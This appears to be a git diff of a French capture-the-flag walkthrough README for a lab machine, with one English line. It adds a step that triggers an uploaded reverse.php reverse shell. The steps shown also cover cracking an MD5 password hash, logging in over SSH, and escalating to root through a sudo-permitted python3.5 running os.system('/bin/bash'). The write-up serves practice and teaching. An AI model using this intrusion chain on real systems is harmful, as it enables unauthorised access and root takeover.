@@ -53,7 +53,14 @@ Téléversez un fichier reverse.php (celui present dans le repo) pour tester l'a
 put reverse.php
 ```
 
-### 4. Exploration des fichiers
+### 4. Declencher le Reverse Shell:
+
+On the attacker machine navigate to:
+```url
+http://[target_ip]/files/reverse.php
+```
+
+### 5. Exploration des fichiers
 A partir du reverseshell listez les fichiers dans le répertoire /home
 ```bash
 ls -a /home
@@ -72,7 +79,7 @@ Lisez le contenu du fichier important.txt
 cat /home/important.txt
 ```
 
-### 5. Recherche de scripts cachés
+### 6. Recherche de scripts cachés
 Recherchez un script nommé .runme.sh
 ```bash
 find / -name ".runme.sh" 2>/dev/null
@@ -99,20 +106,20 @@ Result:
 ```
 La sortie contient une chaîne cryptée à côté de shrek. Décryptons-la.
 
-### 6. Décrypter le hachage du mot de passe :
+### 7. Décrypter le hachage du mot de passe :
 Tout d'abord, vérifiez le modèle de hachage à l'aide d'un outil d'analyse de hachage, qui identifie le type de hachage MD5 ou MD4. Utilisez un outil de décryptage MD5 pour décrypter le hachage
 
 Résultat :
 ```txt
 youaresmart
 ```
-### 7. Accès SSH
+### 8. Accès SSH
 Connectez-vous à la machine via SSH avec l'utilisateur shrek
 ```bash
 ssh shrek@[target_ip]
 ```
 
-### 8. Vérification des privilèges sudo
+### 9. Vérification des privilèges sudo
 Vérifions les commandes que l'utilisateur shrek peut exécuter avec sudo.
 ```bash
 sudo -l
@@ -122,7 +129,7 @@ Result:
 (root) NOPASSWD: /usr/bin/python3.5
 ```
 
-### 9.Utiliser Python pour faire apparaître le shell racine :
+### 10.Utiliser Python pour faire apparaître le shell racine :
 
 - Exécuter Python en tant que root :
 ```bash
@@ -133,7 +140,7 @@ sudo /usr/bin/python3.5
 import os
 os.system("/bin/bash")
 ```
-### 10. Accès au répertoire root
+### 101. Accès au répertoire root
 Accédez au répertoire /root et listez les fichiers.
 ```bash
 cd /root
